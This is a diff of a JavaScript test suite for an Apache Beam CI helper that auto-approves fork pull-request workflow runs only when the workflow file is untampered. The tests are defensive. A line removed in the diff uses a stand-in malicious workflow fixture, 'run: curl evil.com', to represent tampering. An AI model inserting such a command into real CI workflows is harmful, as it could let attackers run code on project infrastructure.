@@ -40,7 +40,31 @@ function makeCore() {
 const CONTEXT = { repo: { owner: 'apache', repo: 'beam' } };
 const SHA_1 = '1111111111111111111111111111111111111111';
 const SHA_2 = '2222222222222222222222222222222222222222';
+const MERGE_BASE_SHA = '3333333333333333333333333333333333333333';
+const BLOB_SHA_MASTER = 'aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa';
+const BLOB_SHA_OLD_MASTER = 'bbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbb';
+const BLOB_SHA_TAMPERED = 'cccccccccccccccccccccccccccccccccccccccc';
 const TRUSTED_CONTENT = 'name: PR Signal\non:\n  pull_request:\npermissions: {}\n';
+const OLD_MASTER_CONTENT =
+  'name: PR Signal\non:\n  pull_request:\n# older master revision\npermissions: {}\n';
+const TAMPERED_CONTENT = 'name: PR Signal\nruns-on: [self-hosted]\n';
+
+function fileResp(content, blobSha) {
+  return {
+    data: {
+      type: 'file',
+      sha: blobSha,
+      content: Buffer.from(content, 'utf8').toString('base64'),
+      encoding: 'base64',
+    },
+  };
+}
+
+function notFoundError() {
+  const err = new Error('Not Found');
+  err.status = 404;
+  return err;
+}
 
 function withTempTrustedWorkflow(fn) {
   const dir = fs.mkdtempSync(path.join(os.tmpdir(), 'pr-signal-test-'));
@@ -49,6 +73,45 @@ function withTempTrustedWorkflow(fn) {
   return Promise.resolve()
     .then(() => fn(filePath))
     .finally(() => fs.rmSync(dir, { recursive: true, force: true }));
+}
+
+function makeApproveGithub({
+  runs,
+  pulls,
+  compareImpl,
+  getContentImpl,
+  approvedIds,
+}) {
+  return {
+    rest: {
+      actions: {
+        listWorkflowRuns: 'listWorkflowRuns',
+        approveWorkflowRun: async ({ run_id }) => {
+          approvedIds.push(run_id);
+        },
+      },
+      pulls: {
+        list: async () => ({ data: pulls }),
+      },
+      search: {
+        issuesAndPullRequests: async () => ({ data: { items: [] } }),
+      },
+      repos: {
+        compareCommitsWithBasehead:
+          compareImpl ||
+          (async () => ({
+            data: { merge_base_commit: { sha: MERGE_BASE_SHA } },
+          })),
+        getContent: getContentImpl,
+      },
+    },
+    paginate: async (endpoint) => {
+      if (endpoint === 'listWorkflowRuns') {
+        return runs;
+      }
+      return [];
+    },
+  };
 }
 
 test('findOpenPrsByHeadSha: resolves from pulls.list without Search API call', async () => {
@@ -115,46 +178,35 @@ test('findOpenPrsByHeadSha: falls back to Search API and validates head SHA', as
   );
 });
 
-test('approvePrSignal: approves safe pending PR Signal run for open fork PR', async () => {
+test('approvePrSignal: approves when head_sha matches master trustedSignalHash (fast path)', async () => {
   await withTempTrustedWorkflow(async (trustedWorkflowPath) => {
     const approvedIds = [];
-    const github = {
-      rest: {
-        actions: {
-          listWorkflowRuns: 'listWorkflowRuns',
-          approveWorkflowRun: async ({ run_id }) => {
-            approvedIds.push(run_id);
+    const fetchedRefs = [];
+    const github = makeApproveGithub({
+      approvedIds,
+      pulls: [{ number: 41893, base: { ref: 'master' }, head: { sha: SHA_1 } }],
+      runs: [
+        {
+          id: 9001,
+          path: '.github/workflows/pr_signal.yml',
+          event: 'pull_request',
+          status: 'completed',
+          conclusion: 'action_required',
+          head_sha: SHA_1,
+          head_repository: {
+            full_name: 'contributor/beam',
+            name: 'beam',
+            owner: { login: 'contributor' },
           },
         },
-        pulls: {
-          list: async () => ({
-            data: [
-              { number: 41893, base: { ref: 'master' }, head: { sha: SHA_1 } },
-            ],
-          }),
-          listFiles: 'listFiles',
-        },
+      ],
+      getContentImpl: async ({ owner, repo, ref }) => {
+        assert.equal(owner, 'apache');
+        assert.equal(repo, 'beam');
+        fetchedRefs.push(ref);
+        return fileResp(TRUSTED_CONTENT, BLOB_SHA_MASTER);
       },
-      paginate: async (endpoint) => {
-        if (endpoint === 'listWorkflowRuns') {
-          return [
-            {
-              id: 9001,
-              path: '.github/workflows/pr_signal.yml',
-              event: 'pull_request',
-              status: 'completed',
-              conclusion: 'action_required',
-              head_sha: SHA_1,
-              head_repository: { name: 'beam', owner: { login: 'contributor' } },
-            },
-          ];
-        }
-        if (endpoint === 'listFiles') {
-          return [{ filename: 'sdks/rust/Cargo.toml', status: 'modified' }];
-        }
-        return [];
-      },
-    };
+    });
 
     const core = makeCore();
     const res = await approvePrSignal({
@@ -166,287 +218,244 @@ test('approvePrSignal: approves safe pending PR Signal run for open fork PR', as
 
     assert.deepEqual(approvedIds, [9001]);
     assert.deepEqual(res, { approved: [9001], skipped: [] });
+    assert.deepEqual(fetchedRefs, [SHA_1]);
   });
 });
 
-test('approvePrSignal: skips run if PR modifies .github/workflows/pr_signal.yml', async () => {
+test('approvePrSignal: approves older unmodified fork (head blob matches merge base) and pre-signal fork (both 404)', async () => {
   await withTempTrustedWorkflow(async (trustedWorkflowPath) => {
     const approvedIds = [];
-    const github = {
-      rest: {
-        actions: {
-          listWorkflowRuns: 'listWorkflowRuns',
-          approveWorkflowRun: async ({ run_id }) => {
-            approvedIds.push(run_id);
-          },
-        },
-        pulls: {
-          list: async () => ({
-            data: [
-              { number: 500, base: { ref: 'master' }, head: { sha: SHA_1 } },
-            ],
-          }),
-          listFiles: 'listFiles',
-        },
-      },
-      paginate: async (endpoint) => {
-        if (endpoint === 'listWorkflowRuns') {
-          return [
-            {
-              id: 9002,
-              path: '.github/workflows/pr_signal.yml',
-              event: 'pull_request',
-              status: 'completed',
-              conclusion: 'action_required',
-              head_sha: SHA_1,
-              head_repository: { name: 'beam', owner: { login: 'attacker' } },
-            },
-          ];
-        }
-        if (endpoint === 'listFiles') {
-          return [
-            {
-              filename: '.github/workflows/pr_signal.yml',
-              status: 'modified',
-            },
-          ];
-        }
-        return [];
-      },
+    const baseRun = {
+      id: 9010,
+      path: '.github/workflows/pr_signal.yml',
+      event: 'pull_request',
+      conclusion: 'action_required',
+      head_sha: SHA_1,
+      head_repository: { full_name: 'forkuser/beam' },
     };
+    const pulls = [{ number: 41900, base: { ref: 'master' }, head: { sha: SHA_1 } }];
 
-    const core = makeCore();
-    const res = await approvePrSignal({
-      github,
+    // Case 1: older master revision unmodified at head_sha
+    const gh1 = makeApproveGithub({
+      approvedIds,
+      pulls,
+      runs: [baseRun],
+      getContentImpl: async ({ ref }) => {
+        if (ref === SHA_1 || ref === MERGE_BASE_SHA) {
+          return fileResp(OLD_MASTER_CONTENT, BLOB_SHA_OLD_MASTER);
+        }
+        throw notFoundError();
+      },
+    });
+    const res1 = await approvePrSignal({
+      github: gh1,
       context: CONTEXT,
-      core,
+      core: makeCore(),
       trustedWorkflowPath,
     });
+    assert.deepEqual(res1, { approved: [9010], skipped: [] });
 
-    assert.deepEqual(approvedIds, []);
-    assert.deepEqual(res, { approved: [], skipped: [9002] });
-    assert.equal(core.warnings.length, 1);
-  });
-});
-
-test('approvePrSignal: skips non-pr_signal workflows and superseded/closed PR runs', async () => {
-  await withTempTrustedWorkflow(async (trustedWorkflowPath) => {
-    const approvedIds = [];
-    const github = {
-      rest: {
-        actions: {
-          listWorkflowRuns: 'listWorkflowRuns',
-          approveWorkflowRun: async ({ run_id }) => {
-            approvedIds.push(run_id);
-          },
-        },
-        pulls: {
-          list: async () => ({ data: [] }),
-          listFiles: 'listFiles',
-        },
-        search: {
-          issuesAndPullRequests: async () => ({ data: { items: [] } }),
-        },
+    // Case 2: fork branched before pr_signal.yml existed on master (both 404)
+    const gh2 = makeApproveGithub({
+      approvedIds,
+      pulls,
+      runs: [{ ...baseRun, id: 9011 }],
+      getContentImpl: async () => {
+        throw notFoundError();
       },
-      paginate: async (endpoint) => {
-        if (endpoint === 'listWorkflowRuns') {
-          return [
-            {
-              id: 9003,
-              path: '.github/workflows/beam_PreCommit_Java.yml',
-              event: 'pull_request',
-              conclusion: 'action_required',
-              head_sha: SHA_1,
-            },
-            {
-              id: 9004,
-              path: '.github/workflows/pr_signal.yml',
-              event: 'pull_request',
-              conclusion: 'action_required',
-              head_sha: SHA_2,
-            },
-          ];
-        }
-        return [];
-      },
-    };
-
-    const core = makeCore();
-    const res = await approvePrSignal({
-      github,
+    });
+    const res2 = await approvePrSignal({
+      github: gh2,
       context: CONTEXT,
-      core,
+      core: makeCore(),
       trustedWorkflowPath,
     });
-
-    assert.deepEqual(approvedIds, []);
-    assert.deepEqual(res, { approved: [], skipped: [9004] });
+    assert.deepEqual(res2, { approved: [9011], skipped: [] });
+    assert.deepEqual(approvedIds, [9010, 9011]);
   });
 });
 
-test('approvePrSignal: verifies SHA-256 fallback when PR hits 3000-file listFiles cap', async () => {
+test('approvePrSignal: rejects modified, added, deleted, or symlinked pr_signal.yml at run.head_sha', async () => {
   await withTempTrustedWorkflow(async (trustedWorkflowPath) => {
-    const approvedIds = [];
-    const hugeFileList = Array.from({ length: 3000 }, (_, i) => ({
-      filename: `file_${i}.txt`,
-      status: 'modified',
-    }));
+    const baseRun = {
+      id: 9020,
+      path: '.github/workflows/pr_signal.yml',
+      event: 'pull_request',
+      conclusion: 'action_required',
+      head_sha: SHA_1,
+      head_repository: { full_name: 'attacker/beam' },
+    };
+    const pulls = [{ number: 500, base: { ref: 'master' }, head: { sha: SHA_1 } }];
 
-    const makeGithub = (getContentImpl) => ({
-      rest: {
-        actions: {
-          listWorkflowRuns: 'listWorkflowRuns',
-          approveWorkflowRun: async ({ run_id }) => {
-            approvedIds.push(run_id);
-          },
-        },
-        pulls: {
-          list: async () => ({
-            data: [
-              { number: 600, base: { ref: 'master' }, head: { sha: SHA_1 } },
-            ],
-          }),
-          listFiles: 'listFiles',
-        },
-        repos: {
-          getContent: getContentImpl,
-        },
+    const scenarios = [
+      // Modified relative to merge base
+      async ({ ref }) =>
+        ref === SHA_1
+          ? fileResp(TAMPERED_CONTENT, BLOB_SHA_TAMPERED)
+          : fileResp(OLD_MASTER_CONTENT, BLOB_SHA_OLD_MASTER),
+      // Added in fork where merge base did not have pr_signal.yml
+      async ({ ref }) => {
+        if (ref === SHA_1) return fileResp(TAMPERED_CONTENT, BLOB_SHA_TAMPERED);
+        throw notFoundError();
       },
-      paginate: async (endpoint) => {
-        if (endpoint === 'listWorkflowRuns') {
-          return [
-            {
-              id: 9005,
-              path: '.github/workflows/pr_signal.yml',
-              event: 'pull_request',
-              conclusion: 'action_required',
-              head_sha: SHA_1,
-              head_repository: { name: 'beam', owner: { login: 'forkuser' } },
-            },
-          ];
-        }
-        if (endpoint === 'listFiles') {
-          return hugeFileList;
-        }
-        return [];
+      // Deleted in fork where merge base had pr_signal.yml
+      async ({ ref }) => {
+        if (ref === SHA_1) throw notFoundError();
+        return fileResp(OLD_MASTER_CONTENT, BLOB_SHA_OLD_MASTER);
       },
-    });
+      // Replaced with a symlink
+      async () => ({
+        data: {
+          type: 'symlink',
+          sha: BLOB_SHA_MASTER,
+          content: Buffer.from(TRUSTED_CONTENT, 'utf8').toString('base64'),
+          encoding: 'base64',
+        },
+      }),
+    ];
 
-    const contentResult = (forkContent) => async () => ({
-      data: {
-        content: Buffer.from(forkContent, 'utf8').toString('base64'),
-        encoding: 'base64',
-      },
-    });
+    for (const getContentImpl of scenarios) {
+      const approvedIds = [];
+      const core = makeCore();
+      const res = await approvePrSignal({
+        github: makeApproveGithub({
+          approvedIds,
+          pulls,
+          runs: [baseRun],
+          getContentImpl,
+        }),
+        context: CONTEXT,
+        core,
+        trustedWorkflowPath,
+      });
+      assert.deepEqual(approvedIds, []);
+      assert.deepEqual(res, { approved: [], skipped: [9020] });
+      assert.equal(core.warnings.length, 1);
+    }
+  });
+});
 
-    // Tampered fork file -> skipped
+test('approvePrSignal: fails closed on compareCommitsWithBasehead or non-404 getContent errors', async () => {
+  await withTempTrustedWorkflow(async (trustedWorkflowPath) => {
+    const run = {
+      id: 9030,
+      path: '.github/workflows/pr_signal.yml',
+      event: 'pull_request',
+      conclusion: 'action_required',
+      head_sha: SHA_1,
+      head_repository: { full_name: 'forkuser/beam' },
+    };
+    const pulls = [{ number: 600, base: { ref: 'master' }, head: { sha: SHA_1 } }];
+
+    // compareCommitsWithBasehead fails (e.g., unrelated history or 404)
     const core1 = makeCore();
     const res1 = await approvePrSignal({
-      github: makeGithub(contentResult('name: PR Signal\nrun: curl evil.com\n')),
+      github: makeApproveGithub({
+        approvedIds: [],
+        pulls,
+        runs: [run],
+        compareImpl: async () => {
+          throw new Error('No common ancestor');
+        },
+        getContentImpl: async () => fileResp(TRUSTED_CONTENT, BLOB_SHA_MASTER),
+      }),
       context: CONTEXT,
       core: core1,
       trustedWorkflowPath,
     });
-    assert.deepEqual(res1, { approved: [], skipped: [9005] });
+    assert.deepEqual(res1, { approved: [], skipped: [9030] });
+    assert.equal(core1.warnings.length, 1);
 
-    // Identical fork file -> approved
+    // Non-404 getContent error on head_sha
     const core2 = makeCore();
     const res2 = await approvePrSignal({
-      github: makeGithub(contentResult(TRUSTED_CONTENT)),
+      github: makeApproveGithub({
+        approvedIds: [],
+        pulls,
+        runs: [run],
+        getContentImpl: async () => {
+          const err = new Error('Server Error');
+          err.status = 500;
+          throw err;
+        },
+      }),
       context: CONTEXT,
       core: core2,
       trustedWorkflowPath,
     });
-    assert.deepEqual(res2, { approved: [9005], skipped: [] });
+    assert.deepEqual(res2, { approved: [], skipped: [9030] });
+    assert.equal(core2.warnings.length, 1);
 
-    // 404 (fork predates pr_signal.yml on master) -> approved
+    // Non-404 getContent error on merge base
     const core3 = makeCore();
     const res3 = await approvePrSignal({
-      github: makeGithub(async () => {
-        const err = new Error('Not Found');
-        err.status = 404;
-        throw err;
+      github: makeApproveGithub({
+        approvedIds: [],
+        pulls,
+        runs: [run],
+        getContentImpl: async ({ ref }) => {
+          if (ref === SHA_1) throw notFoundError();
+          const err = new Error('Gateway Timeout');
+          err.status = 504;
+          throw err;
+        },
       }),
       context: CONTEXT,
       core: core3,
       trustedWorkflowPath,
     });
-    assert.deepEqual(res3, { approved: [9005], skipped: [] });
-
-    // Non-404 API error -> skipped with warning
-    const core4 = makeCore();
-    const res4 = await approvePrSignal({
-      github: makeGithub(async () => {
-        const err = new Error('Server Error');
-        err.status = 500;
-        throw err;
-      }),
-      context: CONTEXT,
-      core: core4,
-      trustedWorkflowPath,
-    });
-    assert.deepEqual(res4, { approved: [], skipped: [9005] });
-    assert.equal(core4.warnings.length, 1);
-    assert.deepEqual(approvedIds, [9005, 9005]);
+    assert.deepEqual(res3, { approved: [], skipped: [9030] });
+    assert.equal(core3.warnings.length, 1);
   });
 });
 
-test('approvePrSignal: skips same-repo runs and PRs targeting non-master base branches', async () => {
+test('approvePrSignal: skips non-pr_signal workflows, closed/superseded PRs, same-repo runs, and non-master base PRs', async () => {
   await withTempTrustedWorkflow(async (trustedWorkflowPath) => {
     const approvedIds = [];
-    const github = {
-      rest: {
-        actions: {
-          listWorkflowRuns: 'listWorkflowRuns',
-          approveWorkflowRun: async ({ run_id }) => {
-            approvedIds.push(run_id);
-          },
+    const github = makeApproveGithub({
+      approvedIds,
+      pulls: [
+        {
+          number: 700,
+          base: { ref: 'release-2.70.0' },
+          head: { sha: SHA_1 },
         },
-        pulls: {
-          list: async () => ({
-            data: [
-              {
-                number: 700,
-                base: { ref: 'release-2.70.0' },
-                head: { sha: SHA_1 },
-              },
-            ],
-          }),
-          listFiles: 'listFiles',
+      ],
+      runs: [
+        {
+          id: 9040,
+          path: '.github/workflows/beam_PreCommit_Java.yml',
+          event: 'pull_request',
+          conclusion: 'action_required',
+          head_sha: SHA_1,
         },
-      },
-      paginate: async (endpoint) => {
-        if (endpoint === 'listWorkflowRuns') {
-          return [
-            {
-              id: 9006,
-              path: '.github/workflows/pr_signal.yml',
-              event: 'pull_request',
-              conclusion: 'action_required',
-              head_sha: SHA_1,
-              head_repository: {
-                full_name: 'apache/beam',
-                name: 'beam',
-                owner: { login: 'apache' },
-              },
-            },
-            {
-              id: 9007,
-              path: '.github/workflows/pr_signal.yml',
-              event: 'pull_request',
-              conclusion: 'action_required',
-              head_sha: SHA_1,
-              head_repository: {
-                full_name: 'forkuser/beam',
-                name: 'beam',
-                owner: { login: 'forkuser' },
-              },
-            },
-          ];
-        }
-        return [];
-      },
-    };
+        {
+          id: 9041,
+          path: '.github/workflows/pr_signal.yml',
+          event: 'pull_request',
+          conclusion: 'action_required',
+          head_sha: SHA_2,
+          head_repository: { full_name: 'forkuser/beam' },
+        },
+        {
+          id: 9042,
+          path: '.github/workflows/pr_signal.yml',
+          event: 'pull_request',
+          conclusion: 'action_required',
+          head_sha: SHA_1,
+          head_repository: { full_name: 'apache/beam' },
+        },
+        {
+          id: 9043,
+          path: '.github/workflows/pr_signal.yml',
+          event: 'pull_request',
+          conclusion: 'action_required',
+          head_sha: SHA_1,
+          head_repository: { full_name: 'forkuser/beam' },
+        },
+      ],
+      getContentImpl: async () => fileResp(TRUSTED_CONTENT, BLOB_SHA_MASTER),
+    });
 
     const core = makeCore();
     const res = await approvePrSignal({
@@ -457,7 +466,7 @@ test('approvePrSignal: skips same-repo runs and PRs targeting non-master base br
     });
 
     assert.deepEqual(approvedIds, []);
-    assert.deepEqual(res, { approved: [], skipped: [9006, 9007] });
+    assert.deepEqual(res, { approved: [], skipped: [9041, 9042, 9043] });
     assert.equal(core.warnings.length, 1);
   });
 });
